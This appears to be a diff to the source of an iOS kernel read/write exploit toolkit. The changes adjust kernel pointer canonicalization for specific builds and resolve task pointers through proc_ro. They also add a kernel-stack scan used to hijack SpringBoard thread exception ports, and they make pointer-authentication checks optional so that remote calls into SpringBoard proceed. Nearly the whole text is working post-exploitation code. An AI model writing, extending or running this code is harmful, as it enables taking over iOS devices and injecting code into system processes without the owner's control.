@@ -74,7 +74,6 @@ static NSString *const KRWDuoRCErrorDomain = @"com.0xjohnny.krw.duo-rc";
 
 static const uint64_t kDuoVAMask = 0x3ffffffffffULL;
 static const uint64_t kDuoVASign = 0x20000000000ULL;
-static const uint64_t kDuoTagMask = 0x0f00000000000000ULL;
 static const uint64_t kDuoUserVAMask = 0x7fffffffffULL;
 
 enum {
@@ -602,35 +601,68 @@ static BOOL RCQuiesceTransport(uint32_t timeoutMs, krw_log_block_t logger,
     return YES;
 }
 
+/* iPhone15,4 / 24A446 keeps the legacy 0xfffffff... kernel layout whose VA
+ * is 39 bits wide; the 0xfffffe... targets use a 42-bit VA.  Canonicalizing
+ * with the wrong width turns a ptrauth-signed pointer into a non-kernel value:
+ * 0x43b4d965fc689380 -> 39-bit 0xffffffe5fc689380 (valid), 42-bit 0x165fc689380. */
+static BOOL RCIsOldKernelVALayout(void) {
+    const KRWDuoRemoteCallOffsets *o = KRWDuoRemoteCallOffsetsForCurrentTarget();
+    return o != NULL && o->legacy_va39 != 0;
+}
+
+static uint64_t RCVAMask(void) {
+    return RCIsOldKernelVALayout() ? 0x7fffffffffULL : kDuoVAMask;
+}
+
+static uint64_t RCVASign(void) {
+    return RCIsOldKernelVALayout() ? 0x4000000000ULL : kDuoVASign;
+}
+
 static uint64_t RCCanonicalize(uint64_t value) {
-    value &= kDuoVAMask;
-    if (value & kDuoVASign) value |= ~kDuoVAMask;
+    uint64_t mask = RCVAMask();
+    value &= mask;
+    if (value & RCVASign()) value |= ~mask;
     return value;
 }
 
 static BOOL RCIsKernelPointer(uint64_t value) {
-    uint64_t normalized = value | kDuoTagMask;
+    uint64_t normalized = value | 0x0f00000000000000ULL;
     return value != 0 &&
         (normalized & 0xfffffc0000000000ULL) == 0xfffffc0000000000ULL &&
-        (value & kDuoVASign) != 0;
+        (value & RCVASign()) != 0;
 }
 
 static uint64_t RCPointerForAccess(uint64_t raw) {
-    if (RCIsKernelPointer(raw)) return raw;
+    if (!raw) return 0;
+    /* Always strip ptrauth/tag bits before the value is used as an address.
+     * The old tag-tolerant check let signed pointers such as
+     * 0xf0fffe019eff4580 pass unchanged and the following krw read faulted at
+     * the signed address. */
     uint64_t canonical = RCCanonicalize(raw);
-    return (canonical & ~kDuoTagMask) | (raw & kDuoTagMask);
+    if (!RCIsKernelPointer(canonical)) return 0;
+    return canonical;
+}
+
+BOOL RCDuoWorkerIsKernelPointer(uint64_t value) {
+    return RCIsKernelPointer(value);
+}
+
+uint64_t RCDuoWorkerCanonicalizePointer(uint64_t raw) {
+    return RCPointerForAccess(raw);
 }
 
 static uint64_t RCDecodeSMRPointer(uint64_t raw) {
-    uint64_t value = raw & kDuoVAMask;
-    if ((value & kDuoVASign) == 0) {
+    uint64_t mask = RCVAMask();
+    uint64_t sign = RCVASign();
+    uint64_t value = raw & mask;
+    if ((value & sign) == 0) {
         if (!value) return 0;
-        value = (value & ~0x3fffULL & ~kDuoVASign) | kDuoVASign;
+        value = (value & ~0x3fffULL & ~sign) | sign;
     } else {
         value &= ~0x1fULL;
     }
     uint64_t canonical = RCCanonicalize(value);
-    return (canonical & ~kDuoTagMask) | (raw & kDuoTagMask);
+    return canonical;
 }
 
 static BOOL RCReadPointer(uint64_t address, uint64_t *value,
@@ -644,6 +676,32 @@ static BOOL RCReadPointer(uint64_t address, uint64_t *value,
         return NO;
     }
     *value = resolved;
+    return YES;
+}
+
+/* Modern xnu (24A446) does not store the task pointer directly in struct
+ * proc: p_proc_ro is at 0x18 and proc_ro->pr_task at +0x8.  The exact offsets
+ * table uses proc_task = 0 for that layout and this helper resolves the task
+ * object; older layouts keep their direct proc + proc_task address. */
+static BOOL RCTaskForProc(uint64_t proc, uint64_t *taskOut,
+                          NSError **error) {
+    const KRWDuoRemoteCallOffsets *o = &kKRWDuoRemoteCallOffsetsCurrent;
+    if (!proc || !taskOut) {
+        if (error) *error = RCError(20,
+            @"proc task lookup received an empty proc");
+        return NO;
+    }
+    if (o->proc_task != 0) {
+        *taskOut = proc + o->proc_task;
+        return YES;
+    }
+    uint64_t ro = 0, task = 0;
+    if (!RCReadPointer(proc + o->proc_ro, &ro, error,
+                       @"proc.p_proc_ro") ||
+        !RCReadPointer(ro + 0x8, &task, error, @"proc_ro.pr_task")) {
+        return NO;
+    }
+    *taskOut = task;
     return YES;
 }
 
@@ -683,7 +741,9 @@ static BOOL RCResolveProcByPID(pid_t wanted, uint64_t slide,
     }
     uint64_t table = descriptor | UINT64_C(0x00ff000000000000);
     uint64_t index = RCPIDHash((uint32_t)wanted) & (uint32_t)mask;
-    if (!RCIsKernelPointer(table) || index + 5 > mask) {
+    /* index <= mask is the only real bound.  On a fresh boot the hash can
+     * land in the last buckets; never reject a valid in-range index. */
+    if (!RCIsKernelPointer(table) || index > mask) {
         if (error) *error = RCError(23, @"unsafe PID hash bucket");
         return NO;
     }
@@ -1732,8 +1792,8 @@ BOOL krw_duo_signal_injection_probe(krw_log_block_t logger, NSError **error) {
         !RCReadPointer(selfProc + RCProcUthreadList, &firstUthread,
                        &operationError, @"self first uthread")) goto cleanup;
 
-    uint64_t firstThreadVA = firstThread & kDuoVAMask;
-    uint64_t firstUthreadVA = firstUthread & kDuoVAMask;
+    uint64_t firstThreadVA = firstThread & RCVAMask();
+    uint64_t firstUthreadVA = firstUthread & RCVAMask();
     if (firstUthreadVA <= firstThreadVA) {
         operationError = RCError(134,
             @"uthread list did not follow the task's first thread");
@@ -1759,13 +1819,13 @@ BOOL krw_duo_signal_injection_probe(krw_log_block_t logger, NSError **error) {
                                    &operationError,
                                    @"first tagged uthread")) goto cleanup;
 
-    uint64_t listHeadVA = (selfProc + RCProcUthreadList) & kDuoVAMask;
+    uint64_t listHeadVA = (selfProc + RCProcUthreadList) & RCVAMask();
     uint32_t listOffset = UINT32_MAX;
     unsigned listCandidates = 0;
     for (uint32_t offset = 8; offset + 8 <= uthreadSize; offset += 8) {
         uint64_t raw = 0;
         memcpy(&raw, firstSnapshot + offset, sizeof(raw));
-        if ((raw & kDuoVAMask) == listHeadVA) {
+        if ((raw & RCVAMask()) == listHeadVA) {
             listOffset = offset - 8;
             ++listCandidates;
         }
@@ -1777,11 +1837,11 @@ BOOL krw_duo_signal_injection_probe(krw_log_block_t logger, NSError **error) {
         goto cleanup;
     }
 
-    uint64_t helperThreadVA = helperThread & kDuoVAMask;
+    uint64_t helperThreadVA = helperThread & RCVAMask();
     uint64_t currentUthread = firstUthread;
     unsigned traversed = 0;
     for (; traversed < 128 && currentUthread; ++traversed) {
-        uint64_t currentVA = currentUthread & kDuoVAMask;
+        uint64_t currentVA = currentUthread & RCVAMask();
         if (currentVA == helperThreadVA + threadSize) {
             helperUthread = currentUthread;
             break;
@@ -5922,8 +5982,9 @@ BOOL krw_duo_port_probe(krw_log_block_t logger, NSError **error) {
             @"target PID does not resolve to SpringBoard");
         return NO;
     }
-    uint64_t task = proc + o->proc_task;
-    if (!RCReadPointer(task + o->task_threads, &thread, error,
+    uint64_t task = 0;
+    if (!RCTaskForProc(proc, &task, error) ||
+        !RCReadPointer(task + o->task_threads, &thread, error,
                        @"target first thread") ||
         !RCRead64(thread + o->thread_control_port, &rawPort, error,
                   @"target thread control port")) return NO;
@@ -6306,6 +6367,51 @@ static BOOL RCPrepareCrossProcessExceptionReply(
 }
 
 /*
+ * Build-agnostic recovery for Cyanide's blocked TRO helper: if the fixed
+ * kernel-SP slot does not carry the spilled thread_ro, walk the saved frame
+ * chain from the helper's kernel stack and take the qword equal to dummyTro
+ * only when the adjacent exception-mask qword matches (the same rule as
+ * lara-f2's rc_term_find_spilled_tro plus Cyanide's mask validation).
+ */
+static BOOL RCFindTROStackSlot(uint64_t kstack, uint64_t kernelSP,
+                               uint64_t dummyTro, uint64_t masks,
+                               uint64_t *slotOut, uint64_t *maskOut) {
+    uint64_t fp = 0;
+    if (!kstack || !kernelSP || !slotOut) return NO;
+    if (!RCRead64(kstack + 0x50, &fp, NULL, @"TRO scan saved fp")) return NO;
+    for (unsigned frame = 0; frame < 24; ++frame) {
+        fp = RCPointerForAccess(fp);
+        if (!RCIsKernelPointer(fp) || fp <= kernelSP || fp >= kstack) break;
+        uint64_t prev = 0;
+        if (!RCRead64(fp, &prev, NULL, @"TRO scan frame link")) break;
+        uint64_t lo = kernelSP;
+        if (fp > lo && fp - lo > 0x400) lo = fp - 0x400;
+        for (uint64_t slot = lo & ~7ULL; slot + 0x20 <= fp; slot += 8) {
+            uint64_t value = 0;
+            if (!RCRead64(slot, &value, NULL, @"TRO scan slot")) continue;
+            if (value != dummyTro) continue;
+            uint64_t masksA = 0, masksB = 0;
+            BOOL okA = RCRead64(slot + 0x10, &masksA, NULL,
+                                @"TRO scan mask");
+            BOOL okB = RCRead64(slot + 0x18, &masksB, NULL,
+                                @"TRO scan mask");
+            if (okA && masksA == masks) {
+                *slotOut = slot;
+                if (maskOut) *maskOut = masksA;
+                return YES;
+            }
+            if (okB && masksB == masks) {
+                *slotOut = slot;
+                if (maskOut) *maskOut = masksB;
+                return YES;
+            }
+        }
+        fp = prev;
+    }
+    return NO;
+}
+
+/*
  * Kolbicz Cyanide's TRO dance, specialized for iPhone19,4 / 24A94425.
  * XNU signs the exception-action pointer for the real thread; we never copy
  * the PAC-bound pointer between thread_ro allocations.
@@ -6620,14 +6726,18 @@ static BOOL RCSetExceptionPortWithTRODance(
     if (!RCReadPointer(helperThread + o->thread_machine_kstackptr,
                        &kstackAllocation, error, @"TRO helper kstack") ||
         !RCRead64(kstackAllocation + o->arm_kernel_saved_state_sp,
-                  &kernelSP, error, @"TRO helper saved SP") ||
-        !RCIsKernelPointer(kernelSP)) {
+                  &kernelSP, error, @"TRO helper saved SP")) {
         if (error && !*error) *error = RCError(51,
+            @"TRO helper saved SP could not be read");
+        goto cleanup;
+    }
+    kernelSP = RCPointerForAccess(kernelSP);
+    if (!RCIsKernelPointer(kernelSP)) {
+        if (error) *error = RCError(51,
             @"TRO helper saved SP was not a kernel pointer");
         goto cleanup;
     }
     RCLog(logger, @"RC DUO IO phase=helper-kstack state=done");
-    kernelSP = RCPointerForAccess(kernelSP);
     RCLog(logger, @"RC DUO ARM PARKED kstack=0x%016llx sp=0x%016llx",
           kstackAllocation, kernelSP);
     uint64_t troSlot = kernelSP + kDuoTROStackSlotFromKernelSP;
@@ -6635,9 +6745,24 @@ static BOOL RCSetExceptionPortWithTRODance(
     RCLog(logger,
         @"RC DUO IO phase=stack-signature state=begin tro_slot=0x%016llx mask_slot=0x%016llx",
         troSlot, maskSlot);
-    if (!RCRead64(troSlot, &savedTro, error, @"TRO helper saved X27") ||
-        !RCRead64(maskSlot, &savedMask, error, @"TRO helper saved mask")) {
-        goto cleanup;
+    BOOL fixedSlotOK =
+        RCRead64(troSlot, &savedTro, NULL, @"TRO helper saved X27") &&
+        RCRead64(maskSlot, &savedMask, NULL, @"TRO helper saved mask");
+    if (!fixedSlotOK || savedTro != dummyTro ||
+        savedMask != (uint64_t)masks) {
+        RCLog(logger,
+            @"RC DUO IO phase=stack-signature state=mismatch tro=0x%016llx mask=0x%llx expected_tro=0x%016llx expected_mask=0x%llx scan=begin",
+            savedTro, savedMask, dummyTro, (uint64_t)masks);
+        uint64_t scanSlot = 0, scanMask = 0;
+        if (RCFindTROStackSlot(kstackAllocation, kernelSP, dummyTro,
+                               (uint64_t)masks, &scanSlot, &scanMask)) {
+            troSlot = scanSlot;
+            savedTro = dummyTro;
+            savedMask = scanMask;
+            RCLog(logger,
+                @"RC DUO IO phase=stack-signature state=scan-hit slot=0x%016llx tro=0x%016llx mask=0x%llx",
+                troSlot, savedTro, savedMask);
+        }
     }
     RCLog(logger,
         @"RC DUO IO phase=stack-signature state=done tro=0x%016llx mask=0x%llx",
@@ -8838,8 +8963,9 @@ static BOOL RCDuoRemotePhasePause(
      * overlay can suspend SpringBoard past its watchdog deadline.  Reject
      * that phase before replying to the pending exception.  The overlay path
      * below commits through SpringBoard's restored outer run loop instead. */
-    if (KRWDuoRemoteCallCurrentTarget() ==
-            KRWDuoRemoteCallTarget24A446 &&
+    KRWDuoRemoteCallTarget target = KRWDuoRemoteCallCurrentTarget();
+    if ((target == KRWDuoRemoteCallTarget24A446 ||
+         target == KRWDuoRemoteCallTarget24A446Phone15) &&
         [phase isEqualToString:@"phase-3-commit"]) {
         if (error) *error = RCError(170,
             @"24A446 final nested run loop is disabled");
@@ -9286,9 +9412,15 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay,
             @"RemoteCall milestone requires an exact supported x1 build");
         return NO;
     }
-    // An arm64 slice can execute PACIA as a no-op on this device. Reject it
-    // before touching the target, even if a future carrier clears the gate.
-    if (!krw_duo_pac_self_test(NULL, error)) return NO;
+    // An arm64 slice can execute PACIA as a no-op on this device (for example
+    // when a sideloading runtime hosts the app inside an arm64 process).  The
+    // target path below sets ARM_MACHINE_THREAD_DISABLE_USER_JOP and uses the
+    // kernel's NO_PTRAUTH state conversion, so local PAC signing is optional:
+    // without it any signed-state dispatch fails closed on the unprepared
+    // signer instead of attempting a forged call.
+    BOOL localPACAvailable = krw_duo_pac_self_test(NULL, NULL);
+    RCLog(logger, @"RC DUO HOST local_pacia=%@",
+          localPACAvailable ? @"available" : @"unavailable-no-ptrauth");
     if (!krw_is_ready()) {
         if (error) *error = RCError(2, @"KRW is not initialized");
         return NO;
@@ -9365,8 +9497,10 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay,
                                     &operationError)) {
         goto cleanup;
     }
-    selfTask = selfProc + o->proc_task;
-    targetTask = targetProc + o->proc_task;
+    if (!RCTaskForProc(selfProc, &selfTask, &operationError) ||
+        !RCTaskForProc(targetProc, &targetTask, &operationError)) {
+        goto cleanup;
+    }
     if (!RCRead32(selfTask + o->task_shared_region_slide,
                   &selfSharedCacheSlide, &operationError,
                   @"remote-call self shared-cache slide") ||
@@ -9560,7 +9694,8 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay,
             (uint64_t)getpidSlide, selfSharedCacheSlide]);
         goto cleanup;
     }
-    if (!RCPreparePACSigner(selfTask, targetRopKey, targetJopKey,
+    if (localPACAvailable &&
+        !RCPreparePACSigner(selfTask, targetRopKey, targetJopKey,
                             &pacSigner, &operationError)) {
         goto cleanup;
     }
@@ -9570,11 +9705,14 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay,
     if (!RCDuoTranslateSharedCacheAddress(
             &pacSigner, (uint64_t)(uintptr_t)getpidSymbol, YES,
             &targetGetpid, &operationError, @"getpid")) goto cleanup;
-    RCLog(logger,
-          @"RC DUO PAC prepared thread=0x%016llx cooperative=1 self_slide=0x%08x target_slide=0x%08x target_getpid=0x%016llx",
-          pacSigner.kernelThread, selfSharedCacheSlide,
-          targetSharedCacheSlide, targetGetpid);
-    if ([NSProcessInfo.processInfo.arguments
+    if (localPACAvailable) {
+        RCLog(logger,
+              @"RC DUO PAC prepared thread=0x%016llx cooperative=1 self_slide=0x%08x target_slide=0x%08x target_getpid=0x%016llx",
+              pacSigner.kernelThread, selfSharedCacheSlide,
+              targetSharedCacheSlide, targetGetpid);
+    }
+    if (localPACAvailable &&
+        [NSProcessInfo.processInfo.arguments
             containsObject:@"--rc-worker-getpid-preflight"]) {
         uint64_t signedPC = 0, signedLR = 0;
         if (!RCExecutePACSigner(&pacSigner,
